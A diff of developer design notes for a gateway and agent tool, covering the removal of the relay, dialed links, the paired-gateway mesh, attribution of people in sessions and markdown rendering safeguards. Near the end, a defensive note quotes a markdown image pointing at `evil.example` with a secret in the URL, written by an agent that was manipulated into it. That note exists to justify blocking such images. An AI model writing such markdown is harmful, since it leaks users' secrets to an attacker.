-  clears that gateway's rows at once, so there is no stale window to reason about.
-- **Deletes are found by diffing, never by events.** The publisher compares `host.snapshot()` with
-  what it last sent, every tick. Do not add "notify the relay on delete" hooks as the mechanism;
-  `nudge()` exists for latency only. The digest hashes each entry's canonical JSON (sorted keys,
-  `undefined` dropped), which is why both sides must go through `canonicalJson`: a field order
-  difference would otherwise resync forever.
-- **The sender half of every routed request comes from the connection.** `origin.gateway` is the
-  authenticated socket's name, and `origin.sessionId`, `name` and `engine` come from **the relay's
-  copy of that gateway's registry**, so a `from` the gateway never published is refused (an empty
-  list, "no such session"). A session outside the ceiling can therefore neither be reached nor
-  reach out.
-- **The ceiling is enforced twice, the rules once.** The gateway announces `expose.allow` in
-  `hello` and the relay intersects every rule with it, but the gateway re-checks the op on every
-  inbound frame and re-checks `expose.scope` on the target (`relayPeek` / `relaySend` resolve
-  through `exposedInfo`). A misconfigured or compromised relay cannot widen either.
-- **Owner is per entry, checked against the enrolled set** (`ownerOf` in `relay.ts`). Enrollment
-  holds one `owner` or, with `--owners`, a set; a gateway that negotiated the `owners` feature
-  names each entry's and each team frame's owner (a draft has no entry, so `team.*` frames and
-  every `team.status` edge carry it), and the relay keeps a named owner only when it is enrolled
-  and matches the agent's published entry. A gateway enrolled with one owner speaks for it on
-  every entry. An entry or frame whose owner resolves to nothing is dropped, so removing an owner
-  from the set takes its rows off every list and route at the next reload. `opsBetween`'s
-  `crossOperator`, list projection, origins, the invite budget and `TeamResult.owner` (the lead's,
-  stamped by the relay) all use the two endpoints' owners, never the sockets'.
-- **One enrollment shape, one wire version.** Every `gateways.json` entry is `{hash, enrolledAt,
-  owners?}` (no `owners` = the relay's default owner); an entry in the layout from before 4.0.0
-  (`owner`, `ownersHash`) refuses the relay's start. Relay wire version 2 has owners built in, so
-  a 3.x gateway or relay is refused at hello (`versionMismatch`), never served with one owner
-  standing in for several. A join retry or a `team.status` question under the edge's op still holds only for the owner
-  the edge was accepted with (an edge stored without one fits any). A known `team.status` answer
-  carries the answering agent's owner, stamped by the relay like `TeamResult.owner` (a claim the
-  target may not make falls back to its published entry, never through), so a join recovered
-  after a restart stores `remoteLead.owner` too and is refused for an unprompted mover across owners.
-- **An owner change reaches a connected gateway** (`relay owner` / `relay owners`, then reload) as
-  an `owners` frame (`owner`, `owners`, `defaulted`); the gateway calls `host.ownersChanged`,
-  restamps and republishes, without a reconnect.
-- **Link drops log their cause.** The relay-client's "connection lost" line carries the close
-  code, "after no traffic from the relay" when the heartbeat (2 x `heartbeatMs` + 1 s) terminated
-  it, the link's uptime and a timestamp: an event-loop stall on either side looks like a 1006.
-  Caddy closes proxied websockets on every config reload unless the route sets
-  `stream_close_delay`.
-- **The relay is trusted; the gateway checks stop other gateways, not the relay** (R3.7
-  decision 1). The relay carries roster, owner and origin assertions faithfully, and every
-  gateway-side check (`vouches`, rosters, accepts, owner fits) catches a claim *another gateway*
-  makes that the relay forwards. Nothing is signed end to end, so a compromised relay can forge
-  any origin, owner or roster and is not contained. Run it on a trusted tailnet or behind TLS, and
-  never write docs or UI copy that promise otherwise.
-- **A multi-owner enrollment delegates every listed owner to that gateway.** `enroll mini --owners
-  silkweave,tobias,ruli,dan` lets the mini speak for all four: its key, a bug in its profile owner
-  mapping, or anyone holding its auth key can act as any of them toward every other gateway. Owners
-  separate agents, not people: a shared gateway has one auth key, so everyone holding it is a
-  co-administrator of every owner on it (approvals, sharing, team moves) until per-person login
-  exists. Enroll the smallest set, and keep an owner off a gateway that person does not trust.
-- **Every miss reads the same.** Unknown gateway, unknown session, a rule that denies, a ceiling
-  that denies: `peek` answers nothing and `send` answers `no such session: gateway:id`. Never
-  word them differently; that is how a peer learns what exists behind a rule.
-- **A scoped session stays on its own gateway.** Nothing on the wire carries scope tags, so the
-  composed directory lists no remote rows for a sender with any `scope` and refuses its remote
-  sends. An embedding that scopes sessions and wants federation needs a new design, not a flag.
-- **Remote ids are `gateway:session`, split on the first colon.** Local ids are UUIDs and never
-  contain one; `parseRelayPeerId` also refuses a prefix that is not a valid gateway name, so a
-  stray colon in a bare id still routes locally. The hop chain carries qualified ids across the
-  wire (the relay qualifies bare ones with the sender's gateway), and a delivered message's
-  `origin.sessionId` is the qualified id with `hostId` set, so the recipient's reply routes back
-  through the same composed directory with no special case.
-- **The relay key never reaches a child.** `WORKERDECK_RELAY_KEY` is read once by the CLI and
-  deleted from `process.env`, and `GATEWAY_SECRET_ENV_KEYS` strips it from every engine and shell
-  env. The relay stores only a SHA-256 of each key; `hello` compares digests in constant time, and
-  a wrong key and an unknown gateway close with the same code.
-- **Terminal close codes slow the retry, they do not stop it.** A bad key, a revoked enrollment or
-  a wire version mismatch is logged once and retried at the backoff ceiling (60 s), so fixing the
-  relay side heals the gateway without a restart and a misconfiguration does not spam the log.
-- **Plain `ws://` is allowed.** TLS is optional (`--tls-cert` / `--tls-key`); the relay warns once
-  when it binds off loopback without it. Use a tailnet or a TLS proxy: the gateway key is in the
-  `hello` frame. For a self-signed certificate the gateway sets `relay.caFile`.
-- **Status has no network path.** `GET /status` answers only on `<state-dir>/relay.sock` (0600),
-  never on the relay's port, so a same-host reverse proxy cannot expose it and `--tls-cert` has no
-  bearing on `status`. Do not move it back onto the port behind a loopback check: behind a proxy
-  on the relay's machine every request arrives from loopback. A socket that answers at startup
-  means another relay owns the state dir, and the second refuses to start; one that does not
-  answer is stale from a crash and is replaced.
-- **The relay's request timeout must stay below the requester's** (8 s at the relay, 10 s in
-  `connectRelay`), so a slow target gateway produces the relay's clean `timeout` answer rather than
-  a requester-side abort racing it. Heartbeat is a WS ping every 15 s with the drop at two missed
-  intervals, which is the "half-open socket clears within about 45 s" figure.
+## Dialed links (`server/src/lib/link.ts`)
+
+The relay was removed in 5.0; `connectLink` is the dialing half of its connection and `acceptLink`
+the accepting half, both used by the mesh. `docs/ARCHITECTURE.md` §Across gateways has the shape.
+
+- **A config that still carries `relay` refuses to start**, naming the file (`resolveInstanceConfig`
+  in the CLI), and `createWorkerServer` throws on a `relay` option (`RELAY_REMOVED`). No migration.
+- **Link drops log their cause.** The "connection lost" line carries the close code, "after no
+  traffic from" the far end when the heartbeat (2 x `heartbeatMs` + 1 s) terminated it, and the
+  link's uptime: an event-loop stall on either side looks like a 1006. Caddy closes proxied
+  websockets on every config reload unless the route sets `stream_close_delay`.
+- **Terminal close codes slow the retry, they do not stop it.** A bad key, an unknown gateway or a
+  wire version mismatch (`LINK_CLOSE`) is logged once and retried at the backoff ceiling (60 s), so
+  fixing the far side heals the link without a restart and a misconfiguration does not spam the log.
+- **A far end's request timeout must stay below the requester's** (10 s in `connectLink`), so a slow
+  target produces a clean answer rather than a requester-side abort racing it. Heartbeat is a WS
+  ping every 15 s with the drop at two missed intervals: a half-open socket clears within about 45 s.
+- **Every pending request fails on a drop** (`LinkUnavailableError`); `generation()` counts
+  welcomes, so a caller can tell an answer from a connection that is gone.
+- **An inbound request is answered on the socket it arrived on, or not at all.** A reconnect while
+  the handler runs drops the answer: the new connection may reuse the id for an unrelated request.
+
+## The mesh (`server/src/mesh/`, `/v1/mesh`)
+
+Paired gateways (MESH.md 5.3/5.4): `gateway.json` holds the identity, `mesh.json` (0600) the pairs,
+`MeshService` the links, `mesh/local.ts` this gateway's answers. Absent `mesh` option, no mesh.
+
+- **A pair secret is a `mesh` principal, valid on the `/v1/mesh` upgrade only.** Any other request
+  carrying `x-workerdeck-gateway` plus a valid secret gets 403 before the host's authenticator runs.
+  This includes non-mesh WebSocket upgrades, before any custom authenticator runs. A pending hello
+  is bound to the secret that authenticated its upgrade and is closed on unpair or secret rotation.
+  The pairing link's operator key is spent on one `POST /v1/mesh/join` and never stored.
+- **Exactly one side dials, decided at pairing and stored as `dial`.** The side holding the other's
+  url dials; when both do, the smaller `gatewayId`. Two dialers would replace each other forever.
+- **A second link for a pair replaces the first (generation + 1)**; frames from a replaced link are
+  refused, and its pending requests fail.
+- **Three outcomes, never conflated.** `MeshUnreachableError`: nothing was sent (pair offline).
+  `LinkUnavailableError` after the send: outcome unknown, reported to the model as such and never
+  retried (`OUTCOME_UNKNOWN`). A plain `Error`: the far side refused, with its reason.
+- **Every inbound frame is re-checked on the target gateway** from its own records
+  (`meshTargetReaches`: its edges are authoritative, the sender's exposure and lead are attested),
+  and once more on the woken runner inside `deliver`, including the current link generation.
+  The sender refreshes its own exposure and team after the remote directory lookup. Peer guards apply unchanged; the rate key and
+  the hop chain use the qualified sender id `gatewayId:sessionId`.
+- **`list` answers for the asking gateway, not per session**; the asker filters per sender with
+  `meshReaches` (teammates always, otherwise both exposed, `full` both for send). It is fanned out
+  with a 1.5 s timeout and a 3 s cache, falling back to the last answer. All members of a spanning
+  team are offered to its participating gateways, including local siblings and siblings on a third
+  gateway. A member gateway asks its lead for `teamGateways`, with its current membership operation id.
+  An offline lead cannot attest third-gateway membership, so that lookup fails closed.
+- **Joins reserve the mover** (`reserveJoining`): while it asks, it neither joins nor is joined
+  locally, and the lead's gateway refuses a lead that is joining. Simultaneous mutual joins therefore
+  both refuse. An unknown join outcome sends `leave` best effort; the mover stays unjoined.
+  Creating an agent with a remote lead is refused: create first, then join with a PATCH.
+- **Reconcile clears an edge only on an authoritative `no` / `unknown-agent`**, on every link up and
+  every 5 minutes; silence clears nothing. `isMember` answers `joining` while either agent is joining.
+  Each join mints an operation id, stored on the member as `leadOp` and on the lead in its
+  `remoteMembers` entry. Reconcile and leave compare that operation before clearing, so an old
+  answer or delayed leave cannot remove a later join between the same agents. Mesh protocol 1
+  requires the operation on join and carries it on `isMember` and `leave`.
+- **Leaving is announced, never awaited.** A lead change, release or retire sends `leave` to the
+  other gateway; reconcile repairs a lost one.
+- **`/v1/mesh/rows` de-qualifies this gateway's own ids** so a remote member's `lead` matches the
+  local lead row; stored `remoteMembers` whose rows are missing come back `online: false`.
+- **A team edge keeps the other gateway's name, because the pair may not outlive it.** The lead's
+  gateway stores `RemoteMember.gateway`, the member's stores `remoteLead { gateway, name }` beside
+  `lead` (cleared wherever `lead` is), and `AgentRef.leadGateway` carries it to clients. After an
+  unpair `/v1/mesh/rows` marks the stored member `unpaired` under that name: a client says
+  "unavailable" for it and keeps "offline" for a paired gateway whose link is down. A rename
+  reaches the pair record (`name` frame on the live link, hello otherwise) and, through
+  `MeshLocal.renamed`, every edge stored with that gateway.
+- **A remote row is a guest in the list, never a session.** `meshSessionRows` (`protocol`) turns a
+  `MeshRow` into a `SessionRow` with `remote` set and the reporting gateway's `hostId`, so `teamKey`
+  matches. `groupRows` draws it only inside a team that reaches a held row (a remote lead sits in its
+  first held member's project) and drops every other one. `SessionBrowser` gives it no selection,
+  menu, rename or grip; anything that acts on rows takes `localRows`. A client that lists the paired
+  gateway itself passes its id in `held`: the copy is left out and a `gatewayId:agentId` lead resolves
+  to the row it holds (`SessionRow.gatewayId`, stamped from `meshPairs().gatewayId`). Both clients build
+  the list with `meshListRows`, which also stamps `leadGateway` on a member of a remote lead: an
+  offline gateway reports no lead row, so the member stays top-level and its card says whose it is.
+- **A cross-gateway drop asks the mover's gateway only.** `teamDropRefusal` allows it where
+  `MeshLinks` says the mover's gateway is paired with the lead's and the link is `online`;
+  `teamMoveLead` names the lead `gatewayId:agentId`, and the host passes the mover's own `hostId` as
+  the lead's in the `runTeamMove` plan. Such a move is never held optimistically (`teamMovePatches`),
+  and a remote sibling is never renumbered.
 
 ## Remote mode (`tailscale serve`)
 
@@ -2277,6 +2199,37 @@ Verified 2026-11-26 against tailscale 1.104.7 (macOS) with a header-echo server 
   (0600 file) is the fallback for an unattended box, not a Keychain workaround.
 - **The node's own requests to its ts.net name go through `serve`** and carry its own tailnet IP and
   login, which makes a local end-to-end probe possible without a second device.
+
+## People in sessions (`author`, the `<from>` envelope)
+
+- **Attribution only, never authorization.** `resolvePerson` (`server/src/lib/person.ts`) takes `Tailscale-User-Login`
+  / `-Name` only when `people.identityHeaders` (the CLI sets it in remote mode), then the client's `person` (WS query,
+  `x-workerdeck-person` header, self-asserted), then `people.default` (the CLI fills in the tailnet node owner from
+  `tailscale status --json` in the background), then "local operator". A gateway without `people` (the library
+  default) names nobody: no `author`, no `you`, no envelope, so embeddings see no change.
+- **Pictures follow the resolved identity.** A write accepts no target key. Two clients claiming the same name
+  share a picture unless trusted Serve logins distinguish them. Enable identity headers only behind a trusted
+  proxy. With a Serve login the gateway imports `Tailscale-User-Profile-Pic` once per changed HTTPS URL
+  (no redirects, five seconds, 512 KiB). Never persist or log the URL. A manual upload wins over an in-flight
+  download and future imports until cleared. Clearing allows Serve to supply the next picture. Pictures are
+  local to each gateway. Mesh synchronization is a follow-up.
+- **"Your name"** is the client's `person`: the dashboard's Settings (stored per browser, applied to every cached
+  client at once) and VS Code's `workerdeck.person` (host clients and the webview transports' headers). It is kept out
+  of `WorkerDeckClient.identityKey`, so a rename keeps drafts and caches; open sockets keep the old name until they
+  reconnect.
+- **A solo conversation reaches the model byte for byte as before.** `attribute` (`server/src/services/people.ts`)
+  records the conversation's first author on the record (`people`, keyed by conversation `n`, so a cut resets it
+  without a write); only from the second distinct person on is a person's text wrapped in
+  `<from name=".." login="..">`, the first wrapped one with a framing paragraph. Slash commands and attachment-only
+  messages are never counted or wrapped; peer, synthetic and reset prompts carry no author.
+- **The envelope goes through `withPeerContext`, never around `sendMessage`**, so the echo (`user_message`) keeps the
+  bare text and `author`. `withoutPeerContext` inverts it on replay (claude, codex, and the ACP user-chunk flush,
+  which before this inverted nothing); an unwrapped human prompt on replay takes `config.firstAuthor`, since wrapping
+  starts at the second person. The provider engine restores its own event log, so it needs no inverse.
+- **Create and cut prompts carry the person who wrote them** (`promptAuthor`, `pendingPrompt.author`) and set the new
+  conversation's first author. `permission_resolved` names the winning client decision's `author`; the author is
+  stripped before the decision reaches an engine.
+- Unread counts and notifications ignore authors. Native clients do not display human profile pictures.
 
 ## Server, profiles & auth
 
@@ -3436,6 +3389,12 @@ Five filters sit on the replay/live path, and compose. Keep them distinct:
   roots draws `image unavailable`, never a fetch against the page origin. `data:` images stay dropped
   by sanitize, as before. Both markdown renderers must pass `MARKDOWN_REHYPE_PLUGINS`: one that keeps
   Streamdown's defaults silently loses every local image.
+- **A markdown link to a host file is shielded the same way.** Harden replaces a link it rejects
+  with its text plus ` [blocked]`, and it rejects bare relative paths (`art/x.png`), `file://` URLs and
+  `path:line` targets before `Link` ever sees them. The same plugin moves every href `parseFileLink`
+  reads as a file onto `https://local-link.invalid/`; `Link` decodes it into the editor-opening button,
+  and with no file opener it draws plain text, never an anchor to the reserved host. Web, `mailto:`,
+  anchor and script hrefs are not shielded and stay harden's to judge.
 - **A remote markdown image is never loaded, only linked.** An `<img>` fetches the moment it renders,
   so markdown an agent was talked into writing (`![](https://evil.example/?d=<secret>)`) would
   exfiltrate with zero clicks. `MarkdownImage` renders any `http(s)` source other than the shielded
